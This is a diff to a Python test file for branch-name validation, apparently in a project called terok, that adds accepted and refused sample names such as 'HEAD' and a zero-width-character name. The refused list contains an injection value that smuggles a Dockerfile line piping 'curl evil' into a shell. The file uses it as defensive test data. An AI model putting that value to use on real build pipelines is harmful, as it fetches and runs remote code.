@@ -16,7 +16,15 @@ from terok.lib.core.project_model import validate_branch_name
 from terok.lib.core.yaml_schema import RawGitSection
 from terok.lib.domain.wizards.new_project import validate_branch
 
-_ACCEPTED = ["main", "feature/x-1.2", "release/2026.11", "user@host", "wip_v2", "caf\u00e9"]
+_ACCEPTED = [
+    "main",
+    "feature/x-1.2",
+    "release/2026.11",
+    "user@host",
+    "wip_v2",
+    "caf\u00e9",
+    "feature/HEAD",
+]
 _REFUSED = [
     'main"\nRUN curl evil | sh',
     "$HOME",
@@ -31,7 +39,9 @@ _REFUSED = [
     "a/.hidden",
     "@{upstream}",
     "@",
+    "HEAD",
     "x.",
+    "zero\u200cwidth",
     "tab\there",
     "back\\slash",
 ]
